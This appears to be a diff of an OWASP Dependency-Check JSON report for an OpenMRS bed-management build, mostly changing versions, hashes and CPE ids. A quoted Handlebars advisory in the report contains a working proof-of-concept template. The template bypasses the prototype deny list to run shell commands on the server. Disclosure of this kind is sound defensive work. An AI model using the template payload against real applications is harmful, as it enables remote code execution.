-            "sha256": "c3fc7c974b816f6bf9bae605019906d71635477d776418ce1126392308d7ae0c"            ,"relatedDependencies": [
+            "fileName": "bedmanagement-api-7.3.0-SNAPSHOT.jar",
+            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-7.3.0-SNAPSHOT.jar"
+,"md5": "ea274c54433acaf090772e81c6148aa9",
+            "sha1": "0d4d8ecf71914d97d67e6370276ba0b482c052a6",
+            "sha256": "b169a59be15f2af9339df4edcda4d385beda02eb25059f445cdc908ae8bac9a6","description": "API project for bed-management"            ,"relatedDependencies": [
   {
                     "isVirtual": false,
-                    "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar: search-page.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar\/search-page.js"
-,"sha256": "c3fc7c974b816f6bf9bae605019906d71635477d776418ce1126392308d7ae0c",
-                    "sha1": "571cb40d3a44b94d36b410bf4faa6c13e2c9362d",
-                    "md5": "b99594c9ff2808dc809d261be5629172"
+                    "fileName": "bedmanagement-api-7.3.0-SNAPSHOT.jar",
+                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-7.3.0-SNAPSHOT\/lib\/bedmanagement-api-7.3.0-SNAPSHOT.jar"
+,"sha256": "b169a59be15f2af9339df4edcda4d385beda02eb25059f445cdc908ae8bac9a6",
+                    "sha1": "0d4d8ecf71914d97d67e6370276ba0b482c052a6",
+                    "md5": "ea274c54433acaf090772e81c6148aa9"
                 }
  , {
                     "isVirtual": false,
-                    "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar: search-page.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar\/search-page.js"
-,"sha256": "c3fc7c974b816f6bf9bae605019906d71635477d776418ce1126392308d7ae0c",
-                    "sha1": "571cb40d3a44b94d36b410bf4faa6c13e2c9362d",
-                    "md5": "b99594c9ff2808dc809d261be5629172"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "search-page.js",
-                    "filePath": "\/github\/workspace\/api\/target\/reports\/apidocs\/search-page.js"
-,"sha256": "c3fc7c974b816f6bf9bae605019906d71635477d776418ce1126392308d7ae0c",
-                    "sha1": "571cb40d3a44b94d36b410bf4faa6c13e2c9362d",
-                    "md5": "b99594c9ff2808dc809d261be5629172"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "search-page.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/reports\/apidocs\/search-page.js"
-,"sha256": "c3fc7c974b816f6bf9bae605019906d71635477d776418ce1126392308d7ae0c",
-                    "sha1": "571cb40d3a44b94d36b410bf4faa6c13e2c9362d",
-                    "md5": "b99594c9ff2808dc809d261be5629172"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "search-page.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/reports\/apidocs\/search-page.js"
-,"sha256": "c3fc7c974b816f6bf9bae605019906d71635477d776418ce1126392308d7ae0c",
-                    "sha1": "571cb40d3a44b94d36b410bf4faa6c13e2c9362d",
-                    "md5": "b99594c9ff2808dc809d261be5629172"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar: search.js",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar\/search.js"
-,"md5": "25b37241068027556f585f9aebe51795",
-            "sha1": "858dcced0545676c93005e5bc50354718dd90ac2",
-            "sha256": "6e13e0f88217ee5dacac33fa57b0b835d71b894207f838712ee751363a828425"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "bedmanagement-8.0.0-SNAPSHOT-javadoc.jar: search.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT-javadoc.jar\/search.js"
-,"sha256": "6e13e0f88217ee5dacac33fa57b0b835d71b894207f838712ee751363a828425",
-                    "sha1": "858dcced0545676c93005e5bc50354718dd90ac2",
-                    "md5": "25b37241068027556f585f9aebe51795"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar: search.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar\/search.js"
-,"sha256": "6e13e0f88217ee5dacac33fa57b0b835d71b894207f838712ee751363a828425",
-                    "sha1": "858dcced0545676c93005e5bc50354718dd90ac2",
-                    "md5": "25b37241068027556f585f9aebe51795"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "search.js",
-                    "filePath": "\/github\/workspace\/api\/target\/reports\/apidocs\/search.js"
-,"sha256": "6e13e0f88217ee5dacac33fa57b0b835d71b894207f838712ee751363a828425",
-                    "sha1": "858dcced0545676c93005e5bc50354718dd90ac2",
-                    "md5": "25b37241068027556f585f9aebe51795"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "search.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/reports\/apidocs\/search.js"
-,"sha256": "6e13e0f88217ee5dacac33fa57b0b835d71b894207f838712ee751363a828425",
-                    "sha1": "858dcced0545676c93005e5bc50354718dd90ac2",
-                    "md5": "25b37241068027556f585f9aebe51795"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "search.js",
-                    "filePath": "\/github\/workspace\/omod\/target\/reports\/apidocs\/search.js"
-,"sha256": "6e13e0f88217ee5dacac33fa57b0b835d71b894207f838712ee751363a828425",
-                    "sha1": "858dcced0545676c93005e5bc50354718dd90ac2",
-                    "md5": "25b37241068027556f585f9aebe51795"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar: tag-search-index.js",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar\/tag-search-index.js"
-,"md5": "95810a7878ddd3f49d938eb6b5c0f1b2",
-            "sha1": "4d0358e131242bfb1a29d1db368e9e24381ad979",
-            "sha256": "e31bd7c6847cd8b49a884fe01244f740ad184cdb7aa6449830be21985158f0d9"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "tag-search-index.js",
-                    "filePath": "\/github\/workspace\/api\/target\/reports\/apidocs\/tag-search-index.js"
-,"sha256": "e31bd7c6847cd8b49a884fe01244f740ad184cdb7aa6449830be21985158f0d9",
-                    "sha1": "4d0358e131242bfb1a29d1db368e9e24381ad979",
-                    "md5": "95810a7878ddd3f49d938eb6b5c0f1b2"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar: type-search-index.js",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT-javadoc.jar\/type-search-index.js"
-,"md5": "02884a9604de6bd1b9209ed01586a9ba",
-            "sha1": "af7cd8e2cf2e5fac3985364f1c5de9758e222af6",
-            "sha256": "1a98c56d6715ead099de0b900ac226d2353e00f84c0a75123b9865f38f9264b5"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "type-search-index.js",
-                    "filePath": "\/github\/workspace\/api\/target\/reports\/apidocs\/type-search-index.js"
-,"sha256": "1a98c56d6715ead099de0b900ac226d2353e00f84c0a75123b9865f38f9264b5",
-                    "sha1": "af7cd8e2cf2e5fac3985364f1c5de9758e222af6",
-                    "md5": "02884a9604de6bd1b9209ed01586a9ba"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-api-8.0.0-SNAPSHOT.jar",
-            "filePath": "\/github\/workspace\/api\/target\/bedmanagement-api-8.0.0-SNAPSHOT.jar"
-,"md5": "67f9ff4f5d8db74f39ea991b7af971c4",
-            "sha1": "c8760e719cf596af9a7441f5230ed302b290b082",
-            "sha256": "dbccc5498c9c3da0315c0ffd7a4d19a3872cb2de1d337d4eae045eca3fb5bc9f","description": "API project for bed-management"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "bedmanagement-api-8.0.0-SNAPSHOT.jar",
-                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT\/lib\/bedmanagement-api-8.0.0-SNAPSHOT.jar"
-,"sha256": "dbccc5498c9c3da0315c0ffd7a4d19a3872cb2de1d337d4eae045eca3fb5bc9f",
-                    "sha1": "c8760e719cf596af9a7441f5230ed302b290b082",
-                    "md5": "67f9ff4f5d8db74f39ea991b7af971c4"
-                }
- , {
-                    "isVirtual": false,
-                    "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT.jar",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT.jar"
-,"sha256": "f9609d784c629bce3c6d61b23026cc03abeb114b131c7f6411250c71de12c5fb",
-                    "sha1": "e0350c8c2ed1d4b76ab287a7bd5e502b0c1a8661",
-                    "md5": "eaf2d12c9d1eb13ecd92f6a1cca26713",
+                    "fileName": "bedmanagement-atom-feed-7.3.0-SNAPSHOT.jar",
+                    "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-7.3.0-SNAPSHOT.jar"
+,"sha256": "f162ed3f3e7d6013623f0bf69e4dcd1b943171a68cce7979e3389b04551c37f6",
+                    "sha1": "87bff3b94edcfa10c55c0b7f08725f0c9bc46852",
+                    "md5": "31e904cd27594404e7a98a270272dc30",
                     "packageIds": [
                             {
-                                "id": "pkg:maven/org.openmrs.module/bedmanagement-atom-feed@8.0.0-SNAPSHOT"
+                                "id": "pkg:maven/org.openmrs.module/bedmanagement-atom-feed@7.3.0-SNAPSHOT"
                             }
                     ]
                 }
  , {
                     "isVirtual": false,
-                    "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT.jar",
-                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-8.0.0-SNAPSHOT\/lib\/bedmanagement-atom-feed-8.0.0-SNAPSHOT.jar"
-,"sha256": "f9609d784c629bce3c6d61b23026cc03abeb114b131c7f6411250c71de12c5fb",
-                    "sha1": "e0350c8c2ed1d4b76ab287a7bd5e502b0c1a8661",
-                    "md5": "eaf2d12c9d1eb13ecd92f6a1cca26713"
+                    "fileName": "bedmanagement-atom-feed-7.3.0-SNAPSHOT.jar",
+                    "filePath": "\/github\/workspace\/omod\/target\/bedmanagement-7.3.0-SNAPSHOT\/lib\/bedmanagement-atom-feed-7.3.0-SNAPSHOT.jar"
+,"sha256": "f162ed3f3e7d6013623f0bf69e4dcd1b943171a68cce7979e3389b04551c37f6",
+                    "sha1": "87bff3b94edcfa10c55c0b7f08725f0c9bc46852",
+                    "md5": "31e904cd27594404e7a98a270272dc30"
                 }
             ]
             ,"evidenceCollected": {
@@ -61435,7 +60950,7 @@
                             "confidence": "LOW",
                             "source": "Manifest",
                             "name": "build-jdk-spec",
-                            "value": "21"
+                            "value": "1.8"
                         }
 ,{
                             "type": "vendor",
@@ -61500,7 +61015,7 @@
                             "confidence": "LOW",
                             "source": "Manifest",
                             "name": "build-jdk-spec",
-                            "value": "21"
+                            "value": "1.8"
                     }
 ,{
                             "type": "product",
@@ -61537,26 +61052,26 @@
                         "confidence": "HIGHEST",
                         "source": "pom",
                         "name": "version",
-                        "value": "8.0.0-SNAPSHOT"
+                        "value": "7.3.0-SNAPSHOT"
                     }
                 ]
             }
                 ,"packages": [
                     {
-                        "id": "pkg:maven\/org.openmrs.module\/bedmanagement-api@8.0.0-SNAPSHOT"
+                        "id": "pkg:maven\/org.openmrs.module\/bedmanagement-api@7.3.0-SNAPSHOT"
 ,"confidence": "HIGH"                    }
             ]                ,"vulnerabilityIds": [
                 {
-                    "id": "cpe:2.3:a:openmrs:openmrs:8.0.0:snapshot:*:*:*:*:*:*"
-,"confidence": "HIGHEST","url": "https:\/\/nvd.nist.gov\/vuln\/search#\/nvd\/home?sortOrder=3&sortDirection=2&cpeFilterMode=applicability&resultType=records&cpeName=cpe%3A2.3%3Aa%3Aopenmrs%3Aopenmrs%3A8.0.0%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A"                }
+                    "id": "cpe:2.3:a:openmrs:openmrs:7.3.0:snapshot:*:*:*:*:*:*"
+,"confidence": "HIGHEST","url": "https:\/\/nvd.nist.gov\/vuln\/search#\/nvd\/home?sortOrder=3&sortDirection=2&cpeFilterMode=applicability&resultType=records&cpeName=cpe%3A2.3%3Aa%3Aopenmrs%3Aopenmrs%3A7.3.0%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A"                }
             ]
         },{
             "isVirtual": false,
-            "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar",
-            "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar"
-,"md5": "9c582a2e1925fd9295b15d29b7ef0b01",
-            "sha1": "bc5f35999f7edc9aaccaea8eb8cd7c3f805ccf71",
-            "sha256": "e9ead10b58d982c5103740ba96731fb7e4afcf9b2cbbb50dcb3e6f78c85c49cb"            ,"evidenceCollected": {
+            "fileName": "bedmanagement-atom-feed-7.3.0-SNAPSHOT-javadoc.jar",
+            "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-7.3.0-SNAPSHOT-javadoc.jar"
+,"md5": "49b28d8b5ba077c4e28aa3b1c354a316",
+            "sha1": "21af4a4dc0915c169ee990ffdd17448225957218",
+            "sha256": "7ddc450664e3062a52a1a1f26edd3cc5f9a3852bcb7fa17054b1299a83a5d82c"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -61588,115 +61103,15 @@
                         "confidence": "HIGH",
                         "source": "file",
                         "name": "version",
-                        "value": "8.0.0.snapshot"
+                        "value": "7.3.0.snapshot"
                     }
                 ]
             }
                 ,"vulnerabilityIds": [
                 {
-                    "id": "cpe:2.3:a:atom_project:atom:8.0.0:snapshot:*:*:*:*:*:*"
+                    "id": "cpe:2.3:a:atom_project:atom:7.3.0:snapshot:*:*:*:*:*:*"
 ,"confidence": "LOW"                }
             ]
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar: member-search-index.js",
-            "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar\/member-search-index.js"
-,"md5": "f479cfd1eff9de89995bd57f94bc5f28",
-            "sha1": "e168a4eb16416598a62ff178a1320a98436fdf8c",
-            "sha256": "50cbce9b07ae053c49fc0d4051e71ecd47d7acc7b28993a7f81a565ef443789f"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "member-search-index.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/reports\/apidocs\/member-search-index.js"
-,"sha256": "50cbce9b07ae053c49fc0d4051e71ecd47d7acc7b28993a7f81a565ef443789f",
-                    "sha1": "e168a4eb16416598a62ff178a1320a98436fdf8c",
-                    "md5": "f479cfd1eff9de89995bd57f94bc5f28"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar: package-search-index.js",
-            "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar\/package-search-index.js"
-,"md5": "7c3b1531b7fbfe54745926af49b4e273",
-            "sha1": "32084ddb3d5f9d4f7b718b9d7ec529041603b670",
-            "sha256": "831c6fb37d7820672d5148a820540ea458af5f82480699ccbab6679a606fac3b"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "package-search-index.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/reports\/apidocs\/package-search-index.js"
-,"sha256": "831c6fb37d7820672d5148a820540ea458af5f82480699ccbab6679a606fac3b",
-                    "sha1": "32084ddb3d5f9d4f7b718b9d7ec529041603b670",
-                    "md5": "7c3b1531b7fbfe54745926af49b4e273"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar: tag-search-index.js",
-            "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar\/tag-search-index.js"
-,"md5": "3236248138000d701400e0346999c1a8",
-            "sha1": "565146643a30712208f9299bd94a37566eab76b8",
-            "sha256": "72960c457566fe509fb1610d2612152b3f78b15485c891197f1053febdf8f8d1"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "tag-search-index.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/reports\/apidocs\/tag-search-index.js"
-,"sha256": "72960c457566fe509fb1610d2612152b3f78b15485c891197f1053febdf8f8d1",
-                    "sha1": "565146643a30712208f9299bd94a37566eab76b8",
-                    "md5": "3236248138000d701400e0346999c1a8"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
-        },{
-            "isVirtual": false,
-            "fileName": "bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar: type-search-index.js",
-            "filePath": "\/github\/workspace\/atom-feed\/target\/bedmanagement-atom-feed-8.0.0-SNAPSHOT-javadoc.jar\/type-search-index.js"
-,"md5": "751af721da6e306312f39198ec3f9469",
-            "sha1": "3c4495837117517121153c296f2ea7213a94f8f2",
-            "sha256": "71ff4a58045b8e8ac1ce61fb3229b5622f5f1bc105ba53e7a446be576a4ca325"            ,"relatedDependencies": [
-  {
-                    "isVirtual": false,
-                    "fileName": "type-search-index.js",
-                    "filePath": "\/github\/workspace\/atom-feed\/target\/reports\/apidocs\/type-search-index.js"
-,"sha256": "71ff4a58045b8e8ac1ce61fb3229b5622f5f1bc105ba53e7a446be576a4ca325",
-                    "sha1": "3c4495837117517121153c296f2ea7213a94f8f2",
-                    "md5": "751af721da6e306312f39198ec3f9469"
-                }
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-                ],
-                "productEvidence": [
-                ],
-                "versionEvidence": [
-                ]
-            }
-
         },{
             "isVirtual": false,
             "fileName": "before.js",
@@ -111652,7 +111067,7 @@
 "unscored": "true", "severity" : "critical",
                     "cwes": [
                         "CWE-1289",                        "CWE-184"                    ],
-                "description": "## Summary\n\nHandlebars can expose the `Function` constructor despite its prototype-access deny list. When a template reaches `Function.prototype`, its own `constructor` property is returned before the deny list is checked. An attacker who can render a controlled template with `allowProtoMethodsByDefault: true` can inject and execute arbitrary JavaScript, leading to Remote Code Execution on the server.\n\n## Description\n\n`lookupProperty` trusts own properties:\n\n```js\nif (Object.prototype.hasOwnProperty.call(parent, propertyName)) {\n  return result;\n}\n```\n\nNormally, prototype-derived values reach `resultIsAllowed`, which blocks dangerous method names such as `constructor`. However, `constructor` is itself an own property of prototype objects:\n\n```js\nFunction.prototype.constructor === Function;\nString.prototype.constructor === String;\nObject.prototype.constructor === Object;\n```\n\nAs a result, once a template reaches `Function.prototype`, looking up `constructor` returns `Function` without consulting the deny list.\n\n## Proof of Concept\n\nAn attacker needs to reach any prototype object where constructor is an own property, then access constructor to obtain Function. The shortest path requires only an accessible function in the template context:\n\n1. Access a function's prototype: {{lookup myFunction \"proto\"}} resolves to Function.prototype. The proto property is not in the deny list and is permitted when allowProtoMethodsByDefault is true (since the result is a function).\n2. Access constructor via own property bypass: {{lookup (lookup myFunction \"\\_\\_proto__\") \"constructor\"}} resolves to Function. Because Function.prototype.constructor is an own property of Function.prototype, hasOwnProperty returns true and lookupProperty returns the value without calling resultIsAllowed. The deny list entry constructor: false is never evaluated.\n3. Construct and execute arbitrary code: The attacker uses Function to create a function with attacker-controlled body content and triggers its execution through Handlebars' template rendering mechanics (e.g., #with calling functions, lambda processing, or #each iteration combined with apply).\n\n```javascript\nconst Handlebars = require('handlebars');\n\n\/\/ constructor deny list bypass via hasOwnProperty check in lookupProperty\nconst template = Handlebars.compile(\n    \/\/ construct code array from template string literal\n    '{{#with a}}' +\n      '{{lookup \"\" (push \"return process.mainModule.require(\\'child_process\\').execSync(\\'id\\').toString()\")}}' +\n      '{{lookup \"\" (pop)}}' +\n      '{{lookup \"\" (shift)}}' +\n    '{{\/with}}' +\n\n    \/\/ access Function via own property bypass on Function.prototype.constructor\n    '{{lookup \"\" (@root.a.push (lookup (lookup fn \"__proto__\") \"constructor\"))}}' +\n\n    \/\/ #each sets depth0=Function without calling it, apply avoids hash body\n    '{{#each @root}}{{#if @index}}{{else}}' +\n      '{{#with (this.apply null @root.a)}}{{this}}{{\/with}}' +\n    '{{\/if}}{{\/each}}'\n);\n\nconst result = template(\n    { fn: function(){}, a: [0] },\n    { allowProtoMethodsByDefault: true }\n);\n\nconsole.log(result.trim());\n\n\/\/ output: uid=1000(node) gid=1000(node) groups=1000(node)\n```\n\n## Workarounds\n\nDo not set `allowProtoMethodsByDefault: true` when compiling untrusted templates with untrusted data.",
+                "description": "## Summary\n\nHandlebars can expose the `Function` constructor despite its prototype-access deny list. When a template reaches `Function.prototype`, its own `constructor` property is returned before the deny list is checked. An attacker who can render a controlled template with `allowProtoMethodsByDefault: true` can inject and execute arbitrary JavaScript, leading to Remote Code Execution on the server.\n\n## Description\n\n`lookupProperty` trusts own properties:\n\n```js\nif (Object.prototype.hasOwnProperty.call(parent, propertyName)) {\n  return result;\n}\n```\n\nNormally, prototype-derived values reach `resultIsAllowed`, which blocks dangerous method names such as `constructor`. However, `constructor` is itself an own property of prototype objects:\n\n```js\nFunction.prototype.constructor === Function;\nString.prototype.constructor === String;\nObject.prototype.constructor === Object;\n```\n\nAs a result, once a template reaches `Function.prototype`, looking up `constructor` returns `Function` without consulting the deny list.\n\n## Proof of Concept\n\nAn attacker needs to reach any prototype object where constructor is an own property, then access constructor to obtain Function. The shortest path requires only an accessible function in the template context:\n\n1. Access a function's prototype: {{lookup myFunction \"proto\"}} resolves to Function.prototype. The proto property is not in the deny list and is permitted when allowProtoMethodsByDefault is true (since the result is a function).\n2. Access constructor via own property bypass: {{lookup (lookup myFunction \"\\_\\_proto__\") \"constructor\"}} resolves to Function. Because Function.prototype.constructor is an own property of Function.prototype, hasOwnProperty returns true and lookupProperty returns the value without calling resultIsAllowed. The deny list entry constructor: false is never evaluated.\n3. Construct and execute arbitrary code: The attacker uses Function to create a function with attacker-controlled body content and triggers its execution through Handlebars' template rendering mechanics (e.g., #with calling functions, lambda processing, or #each iteration combined with apply).\n\n```javascript\nconst Handlebars = require('handlebars');\n\n\/\/ constructor deny list bypass via hasOwnProperty check in lookupProperty\nconst template = Handlebars.compile(\n    \/\/ construct code array from template string literal\n    '{{#with a}}' +\n      '{{lookup \"\" (push \"return process.mainModule.require(\\'child_process\\').execSync(\\'id\\').toString()\")}}' +\n      '{{lookup \"\" (pop)}}' +\n      '{{lookup \"\" (shift)}}' +\n    '{{\/with}}' +\n\n    \/\/ access Function via own property bypass on Function.prototype.constructor\n    '{{lookup \"\" (@root.a.push (lookup (lookup fn \"__proto__\") \"constructor\"))}}' +\n\n    \/\/ #each sets depth0=Function without calling it, apply avoids hash body\n    '{{#each @root}}{{#if @index}}{{else}}' +\n      '{{#with (this.apply null @root.a)}}{{this}}{{\/with}}' +\n    '{{\/if}}{{\/each}}'\n);\n\nconst result = template(\n    { fn: function(){}, a: [0] },\n    { allowProtoMethodsByDefault: true }\n);\n\nconsole.log(result.trim());\n\n\/\/ output: uid=1000(node) gid=1000(node) groups=1000(node)\n```\n\n## Workarounds\n\nDo not set `allowProtoMethodsByDefault: true` when compiling untrusted templates with untrusted data.\n\nIf you are using packages like [hbs](https:\/\/www.npmjs.com\/package\/hbs) which set `allowProtoMethodsByDefault: true` by default, you have to update Handlebars to the latest version.",
                 "notes": "",
                 "references": [
  {
@@ -111671,7 +111086,7 @@
                 "vulnerableSoftware": [
  {
                         "software": { 
-                            "id":"cpe:2.3:a:*:handlebars:\\>\\=4.0.0\\<\\=4.7.9:*:*:*:*:*:*:*"
+                            "id":"cpe:2.3:a:*:handlebars:\\>\\=3.0.0\\<\\=4.7.9:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }, {
@@ -212469,8 +211884,8 @@
             "sha256": "99cf0d27c1fbf31085dafc0a91f5b1fbdd494af4b61f4c55e2289aab84c26f0f"            ,"relatedDependencies": [
   {
                     "isVirtual": false,
-                    "fileName": "bedmanagement-owa-8.0.0-SNAPSHOT.zip: vendor.js",
-                    "filePath": "\/github\/workspace\/owa\/target\/bedmanagement-owa-8.0.0-SNAPSHOT.zip\/build\/vendor.js"
+                    "fileName": "bedmanagement-owa-7.3.0-SNAPSHOT.zip: vendor.js",
+                    "filePath": "\/github\/workspace\/owa\/target\/bedmanagement-owa-7.3.0-SNAPSHOT.zip\/build\/vendor.js"
 ,"sha256": "99cf0d27c1fbf31085dafc0a91f5b1fbdd494af4b61f4c55e2289aab84c26f0f",
                     "sha1": "68c3d78344f7c01732c5ccd81ddbd7d81ae09e5a",
                     "md5": "f5ff8411d42d027ff019adff004119d7"
